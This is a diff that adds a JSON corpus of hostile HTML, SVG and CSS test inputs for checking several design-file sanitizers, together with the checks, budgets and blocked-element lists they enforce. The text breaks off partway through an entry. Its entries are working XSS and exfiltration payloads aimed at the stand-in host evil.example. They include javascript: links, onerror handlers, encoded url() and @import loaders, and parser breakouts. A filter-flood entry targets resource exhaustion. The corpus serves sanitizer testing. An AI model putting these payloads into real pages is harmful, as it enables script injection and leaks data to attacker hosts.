@@ -1,0 +1,1708 @@
+{
+  "description": "Shared hostile-artboard corpus asserted by all three design sanitizers: Rust src-tauri/src/design_screenshot/sanitize/, Studio src/design-tokens.ts and benchmarks/design-bench/audit.mjs. Assert the expectations, not byte-identical output; entries with filterCounts must also keep exactly that many filter declarations and SVG filter primitives in every sanitizer. Entries with filterParams must keep exactly those SVG filter parameters (tag attr=value for the parameters filter-params bounds, kernelUnitLength and kernelMatrix on filterPrimitives and x, y, width, height and primitiveUnits on <filter>; lowercase names, decoded values, document order) in every sanitizer.",
+  "marker": "evil.example",
+  "checks": {
+    "no-event-handlers": "No surviving tag carries an attribute whose local name starts with on followed by a letter.",
+    "no-external-urls": "No URL attribute keeps a value other than empty, a #fragment or a data:image raster; no non-empty xml:base; no CSS context (style element, style or presentation attribute) (comments read as token separators) holds @import or a url()/image()/image-set()/cross-fade()/element()/src() loader with a scheme or protocol-relative URL.",
+    "no-blocked-elements": "No surviving tag is a blocked element, and no meta carries http-equiv (the Rust screenshotter's own leading CSP meta is ignored).",
+    "filter-budget": "Filter cost stays bounded: at most filterBudget.declarations filter, backdrop-filter, -webkit-filter and -webkit-backdrop-filter declarations (stylesheets and style attributes, comments read as nothing, plus filter presentation attributes), at most filterBudget.primitives filterPrimitives start tags, and every blur() radius and drop-shadow() third length is empty, unitless, a px length up to filterBudget.maxBlurPx, or min(..., <maxBlurPx>px); a drop-shadow() with fewer than three explicit lengths holds no var(), env(), attr() or if().",
+    "shadow-budget": "Shadow cost stays bounded: every box-shadow, -webkit-box-shadow, text-shadow and --shadow* custom property declaration (stylesheets and style attributes, comments read as nothing, ignoring a trailing !important) has at most shadowBudget.maxLayers comma-separated layers; a layer with three or more explicit lengths has its third (blur) bounded like a blur() radius, its fourth (spread) a px length up to shadowBudget.maxSpreadPx or min(..., <maxSpreadPx>px), and no var(), env(), attr() or if() before the blur or, for box shadows and --shadow* properties, before an explicit spread; a layer with fewer lengths holds none of them, except a box-shadow, -webkit-box-shadow or text-shadow value that is entirely var(--shadow...) before !important, so a multi-layer token cannot multiply the layer budget in a comma-separated list. Entries with shadowValues must keep exactly those name:value declarations, in document order (stylesheets first, then style attributes), in every sanitizer.",
+    "filter-params": "SVG filter parameters stay bounded: on filterPrimitives elements every stdDeviation, radius, scale, numOctaves, order, surfaceScale and baseFrequency is a list of numbers (at most two, one for scale, numOctaves and surfaceScale) each with absolute value at most its filterParamBudget cap (FILTER_STD_DEVIATION_MAX, FILTER_MORPHOLOGY_RADIUS_MAX, FILTER_DISPLACEMENT_SCALE_MAX, FILTER_NUM_OCTAVES_MAX, FILTER_CONVOLVE_ORDER_MAX, FILTER_SURFACE_SCALE_MAX, FILTER_BASE_FREQUENCY_MAX), no kernelUnitLength is kept and a kernelMatrix holds exactly orderX * orderY numbers (order 3 when absent). On <filter>, primitiveUnits is absent or userSpaceOnUse; x, y, width and height are numbers or percentages: a percentage keeps width/height up to FILTER_REGION_MAX_PERCENT and x/y from FILTER_REGION_MIN_PERCENT, a unitless bounding-box value the same divided by 100, and with filterUnits=\"userSpaceOnUse\" a number or px length is within ±FILTER_REGION_MAX_USER_SPACE."
+  },
+  "blockedElements": [
+    "script",
+    "noscript",
+    "iframe",
+    "object",
+    "embed",
+    "applet",
+    "base",
+    "link",
+    "frame",
+    "frameset",
+    "fencedframe",
+    "portal",
+    "animate",
+    "animatemotion",
+    "animatetransform",
+    "set",
+    "marquee"
+  ],
+  "urlAttributes": [
+    "src",
+    "href",
+    "srcset",
+    "imagesrcset",
+    "srcdoc",
+    "attributionsrc",
+    "cite",
+    "profile",
+    "classid",
+    "icon",
+    "poster",
+    "data",
+    "action",
+    "formaction",
+    "background",
+    "ping",
+    "manifest",
+    "codebase",
+    "archive",
+    "longdesc",
+    "usemap",
+    "lowsrc",
+    "dynsrc"
+  ],
+  "cssAttributes": [
+    "style",
+    "cursor",
+    "fill",
+    "stroke",
+    "filter",
+    "clip-path",
+    "mask",
+    "mask-image",
+    "marker",
+    "marker-start",
+    "marker-mid",
+    "marker-end",
+    "background"
+  ],
+  "filterBudget": {
+    "maxBlurPx": 24,
+    "declarations": 32,
+    "primitives": 16
+  },
+  "filterParamBudget": {
+    "FILTER_STD_DEVIATION_MAX": 24,
+    "FILTER_MORPHOLOGY_RADIUS_MAX": 3,
+    "FILTER_DISPLACEMENT_SCALE_MAX": 50,
+    "FILTER_NUM_OCTAVES_MAX": 4,
+    "FILTER_CONVOLVE_ORDER_MAX": 5,
+    "FILTER_SURFACE_SCALE_MAX": 10,
+    "FILTER_BASE_FREQUENCY_MAX": 1,
+    "FILTER_REGION_MAX_PERCENT": 200,
+    "FILTER_REGION_MIN_PERCENT": -50,
+    "FILTER_REGION_MAX_USER_SPACE": 4096
+  },
+  "shadowBudget": {
+    "maxLayers": 4,
+    "maxSpreadPx": 64
+  },
+  "filterPrimitives": [
+    "feblend",
+    "fecolormatrix",
+    "fecomponenttransfer",
+    "fecomposite",
+    "feconvolvematrix",
+    "fediffuselighting",
+    "fedisplacementmap",
+    "fedistantlight",
+    "fedropshadow",
+    "feflood",
+    "fefunca",
+    "fefuncb",
+    "fefuncg",
+    "fefuncr",
+    "fegaussianblur",
+    "feimage",
+    "femerge",
+    "femergenode",
+    "femorphology",
+    "feoffset",
+    "fepointlight",
+    "fespecularlighting",
+    "fespotlight",
+    "fetile",
+    "feturbulence"
+  ],
+  "entries": [
+    {
+      "id": "img-src-http",
+      "category": "url-attr",
+      "html": "<img src=\"https://evil.example/a.png\" alt=\"a\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "img-src-protocol-relative",
+      "category": "url-attr",
+      "html": "<img src=\"//evil.example/a.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "img-src-unquoted",
+      "category": "url-attr",
+      "html": "<img src=https://evil.example/a.png>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "a-href-javascript",
+      "category": "url-attr",
+      "html": "<a href=\"javascript:fetch('https://evil.example/')\">x</a>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "a-href-entity-javascript",
+      "category": "url-attr",
+      "html": "<a href=\"jav&#x61;script:alert(1)//evil.example\">x</a>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "a-href-whitespace-scheme",
+      "category": "url-attr",
+      "html": "<a href=\" \thttps://evil.example/\">x</a>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "a-ping",
+      "category": "url-attr",
+      "html": "<a href=\"#ok\" ping=\"https://evil.example/p\">x</a>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "video-poster",
+      "category": "url-attr",
+      "html": "<video poster=\"https://evil.example/p.png\"></video>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "blockquote-cite",
+      "category": "url-attr",
+      "html": "<blockquote cite=\"https://evil.example/q\">q</blockquote>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "svg-use-xlink",
+      "category": "url-attr",
+      "html": "<svg><use xlink:href=\"https://evil.example/s.svg#i\"/></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "svg-image-href",
+      "category": "url-attr",
+      "html": "<svg><image href=\"https://evil.example/i.png\"/></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "svg-feimage",
+      "category": "url-attr",
+      "html": "<svg><filter id=\"f\"><feImage href=\"https://evil.example/f.png\"/></filter></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "xml-base",
+      "category": "url-attr",
+      "html": "<svg xml:base=\"https://evil.example/\"><a href=\"x\">x</a></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "table-background",
+      "category": "url-attr",
+      "html": "<table background=\"https://evil.example/t.png\"><tr><td background=\"//evil.example/d.png\">x</td></tr></table>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "body-background",
+      "category": "url-attr",
+      "html": "<body background=\"https://evil.example/b.png\">x</body>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "input-image-src",
+      "category": "url-attr",
+      "html": "<input type=\"image\" src=\"https://evil.example/i.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "img-lowsrc-dynsrc-longdesc",
+      "category": "url-attr",
+      "html": "<img lowsrc=\"https://evil.example/l.png\" dynsrc=\"https://evil.example/d.avi\" longdesc=\"https://evil.example/ld\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "attributionsrc",
+      "category": "url-attr",
+      "html": "<img attributionsrc=\"https://evil.example/r\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "html-manifest",
+      "category": "url-attr",
+      "html": "<html manifest=\"https://evil.example/m.appcache\"><body>x</body></html>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "usemap-icon",
+      "category": "url-attr",
+      "html": "<img usemap=\"https://evil.example/#m\"><menuitem icon=\"https://evil.example/i.png\"></menuitem>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "data-text-html",
+      "category": "url-attr",
+      "html": "<a href=\"data:text/html,<script>alert(1)</script>evil.example\">x</a>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "data-svg-image",
+      "category": "url-attr",
+      "html": "<img src=\"data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg'><image href='https://evil.example/x'/></svg>\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "img-srcset",
+      "category": "srcset",
+      "html": "<img srcset=\"https://evil.example/a.png 1x, https://evil.example/b.png 2x\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "picture-source-srcset",
+      "category": "srcset",
+      "html": "<picture><source srcset=\"https://evil.example/a.webp\"><img alt=\"p\"></picture>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "link-imagesrcset",
+      "category": "srcset",
+      "html": "<link rel=\"preload\" as=\"image\" imagesrcset=\"https://evil.example/a.png 1x\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "base-href",
+      "category": "base",
+      "html": "<base href=\"https://evil.example/\"><img src=\"a.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "base-uppercase",
+      "category": "base",
+      "html": "<BASE HREF=\"//evil.example/\"><p>x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "meta-refresh",
+      "category": "meta",
+      "html": "<meta http-equiv=\"refresh\" content=\"0;url=https://evil.example/\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "meta-refresh-mixed-case",
+      "category": "meta",
+      "html": "<META HTTP-EQUIV=\"Refresh\" CONTENT=\"1; URL=//evil.example/\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "meta-csp-override",
+      "category": "meta",
+      "html": "<meta http-equiv=\"Content-Security-Policy\" content=\"default-src https://evil.example\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "form-action",
+      "category": "form",
+      "html": "<form action=\"https://evil.example/f\"><button>go</button></form>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "button-formaction",
+      "category": "form",
+      "html": "<form><button formaction=\"https://evil.example/f\">go</button></form>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "input-formaction",
+      "category": "form",
+      "html": "<form><input type=\"submit\" formaction=\"//evil.example/f\"></form>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "script",
+      "category": "blocked",
+      "html": "<script src=\"https://evil.example/s.js\"></script><p>kept</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "script-uppercase-spaces",
+      "category": "blocked",
+      "html": "<SCRIPT\ttype=\"module\">import \"https://evil.example/m.js\"</SCRIPT >",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "iframe-srcdoc",
+      "category": "blocked",
+      "html": "<iframe srcdoc=\"<img src=https://evil.example/x onerror=alert(1)>\"></iframe>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "object-embed-applet",
+      "category": "blocked",
+      "html": "<object data=\"https://evil.example/o\"></object><embed src=\"https://evil.example/e\"><applet code=\"x\" codebase=\"https://evil.example/\"></applet>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "link-stylesheet",
+      "category": "blocked",
+      "html": "<link rel=\"stylesheet\" href=\"https://evil.example/s.css\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "frameset",
+      "category": "blocked",
+      "html": "<frameset><frame src=\"https://evil.example/f\"></frameset>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "portal-fencedframe",
+      "category": "blocked",
+      "html": "<portal src=\"https://evil.example/p\"></portal><fencedframe src=\"https://evil.example/f\"></fencedframe>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "noscript-noembed",
+      "category": "blocked",
+      "html": "<noscript><img src=\"https://evil.example/n.png\"></noscript><noembed><img src=x onerror=alert(1)></noembed>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "marquee",
+      "category": "blocked",
+      "html": "<marquee onstart=\"alert(1)\">m</marquee>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "animate-href",
+      "category": "svg-animation",
+      "html": "<svg><a><animate attributeName=\"href\" values=\"javascript:alert(1);https://evil.example/\"/><text y=\"10\">x</text></a></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "set-href",
+      "category": "svg-animation",
+      "html": "<svg><use href=\"#a\"><set attributeName=\"href\" to=\"https://evil.example/s.svg#a\"/></use></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "animatemotion-transform",
+      "category": "svg-animation",
+      "html": "<svg><rect><animateMotion path=\"M0 0\" onbegin=\"alert(1)\"/><animateTransform attributeName=\"transform\" onend=\"alert(1)\"/></rect></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "svg-onload",
+      "category": "svg-animation",
+      "html": "<svg onload=\"alert(1)\"><circle r=\"2\" onmouseover=\"alert(1)\"/></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "img-onerror",
+      "category": "attr-parsing",
+      "html": "<img src=x onerror=\"fetch('https://evil.example/')\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "slash-separated-handler",
+      "category": "attr-parsing",
+      "html": "<img/src=\"x\"/onerror=alert(1)>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "uppercase-handler",
+      "category": "attr-parsing",
+      "html": "<div OnClIcK=\"alert(1)\">x</div>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "handler-after-quote",
+      "category": "attr-parsing",
+      "html": "<p title=\"a\"onmouseover=\"alert(1)\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "handler-newline-separated",
+      "category": "attr-parsing",
+      "html": "<p\nonclick\n=\n\"alert(1)\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "duplicate-attribute",
+      "category": "attr-parsing",
+      "html": "<img src=\"#ok\" src=\"https://evil.example/a.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "gt-inside-quoted-attr",
+      "category": "attr-parsing",
+      "html": "<p title=\"a>b\" onclick=\"alert(1)\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "backtick-value",
+      "category": "attr-parsing",
+      "html": "<img src=`https://evil.example/a.png`>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "namespaced-handler",
+      "category": "attr-parsing",
+      "html": "<svg><rect xlink:onclick=\"alert(1)\" ev:onclick=\"alert(1)\"/></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "entity-encoded-url",
+      "category": "attr-parsing",
+      "html": "<img src=\"&#104;ttps://evil.example/a.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "style-import",
+      "category": "css",
+      "html": "<style>@import url(\"https://evil.example/a.css\");p{color:red}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "style-import-bare-string",
+      "category": "css",
+      "html": "<style>@import '//evil.example/a.css';</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "style-url-background",
+      "category": "css",
+      "html": "<style>p{background:url(https://evil.example/a.png)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "style-url-escaped-function",
+      "category": "css",
+      "html": "<style>p{background:\\75\\72\\6c(https://evil.example/a.png)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "style-url-escaped-host",
+      "category": "css",
+      "html": "<style>p{background:url(https://\\65 vil.example/a.png)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "style-image-set",
+      "category": "css",
+      "html": "<style>p{background-image:image-set(\"https://evil.example/a.png\" 1x)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "style-font-face-src",
+      "category": "css",
+      "html": "<style>@font-face{font-family:x;src:url(//evil.example/f.woff2)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "style-comment-split-url",
+      "category": "css",
+      "html": "<style>p{background:u/**/rl(https://evil.example/a.png)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "inline-style-url",
+      "category": "css",
+      "html": "<p style=\"background:url('https://evil.example/a.png')\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "inline-style-entity-url",
+      "category": "css",
+      "html": "<p style=\"background:&#x75;rl(https://evil.example/a.png)\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "inline-style-escaped-url",
+      "category": "css",
+      "html": "<p style=\"background:u\\rl(https://evil.example/a.png)\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "svg-presentation-fill",
+      "category": "css",
+      "html": "<svg><rect fill=\"url(https://evil.example/g.svg#a)\" filter=\"url(//evil.example/f.svg#b)\" cursor=\"url(https://evil.example/c.cur), auto\"/></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "css-cross-fade",
+      "category": "css",
+      "html": "<style>p{background:cross-fade(url(https://evil.example/a.png), red 50%)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "attr-url",
+      "category": "indirection",
+      "html": "<style>p{background-image:attr(data-u url)}</style><p data-u=\"https://evil.example/a.png\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "attr-type-url",
+      "category": "indirection",
+      "html": "<style>p{background:attr(data-u type(<url>))}</style><p data-u=\"https://evil.example/a.png\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "var-url-custom-property",
+      "category": "indirection",
+      "html": "<style>:root{--u:url(https://evil.example/a.png)}p{background:var(--u)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "var-inline-custom-property",
+      "category": "indirection",
+      "html": "<p style=\"--u:url(//evil.example/a.png);background:var(--u)\">x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "var-split-url",
+      "category": "indirection",
+      "html": "<style>:root{--a:url(;--b:https://evil.example/a.png)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "svg-style-entity-url",
+      "category": "foreign",
+      "html": "<svg><style>p{background:&#x75;rl(https://evil.example/a.png)}</style></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "math-style-import",
+      "category": "foreign",
+      "html": "<math><style>@import \"https://evil.example/a.css\";</style></math>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "svg-self-closing-style",
+      "category": "foreign",
+      "html": "<svg><style />@import url(https://evil.example/a.css);</svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "html-self-closing-style",
+      "category": "foreign",
+      "html": "<style/>@import url(https://evil.example/a.css);</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "math-mi-escape",
+      "category": "foreign",
+      "html": "<math><mi><svg></math><style>a{b:url(https://evil.example/a.png)}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "svg-foreignobject-style",
+      "category": "foreign",
+      "html": "<svg><foreignObject><style>p{background:url(https://evil.example/a.png)}</style></foreignObject></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "svg-title-integration",
+      "category": "foreign",
+      "html": "<svg><title><img src=\"https://evil.example/a.png\" onerror=\"alert(1)\"></title></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "textarea-script",
+      "category": "foreign",
+      "html": "<textarea></textarea><script>alert(1)</script>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "title-breakout",
+      "category": "foreign",
+      "html": "<title></title><img src=x onerror=alert(1)></title>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "xmp-img",
+      "category": "foreign",
+      "html": "<xmp><img src=x onerror=alert(1)></xmp><img src=\"https://evil.example/a.png\">",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "comment-hidden-script",
+      "category": "foreign",
+      "html": "<!--><script>alert(1)</script>--><p>x</p>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "style-close-in-string",
+      "category": "foreign",
+      "html": "<style>p::before{content:\"</style><img src=x onerror=alert(1)>\"}</style>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "nested-svg-math-close",
+      "category": "foreign",
+      "html": "<svg></p><style><a id=\"</style><img src=x onerror=alert(1)>\"></svg>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "nul-byte-tag",
+      "category": "foreign",
+      "html": "<scr\u0000ipt>alert(1)</scr\u0000ipt><img src=x on\u0000error=alert(1)>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements"
+      ]
+    },
+    {
+      "id": "filter-nested-blur-drop-shadow",
+      "category": "filter",
+      "html": "<style>div{filter:blur(40px) drop-shadow(0 0 200px #000);padding:2px}</style><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div><div>x</div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div></div>",
+      "expect": [
+        "no-event-handlers",
+        "no-external-urls",
+        "no-blocked-elements",
+        "filter-budget"
+      ],
+      "filterCounts": {
+        "declarations": 1,
+        "primitives": 0
+      }
+    },
+    {
+      "id": "filter-inline-declaration-flood",
+      "category": "filter",
+      "html": "<b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 2px red)\"></b><b style=\"filter:drop-shadow(0 0 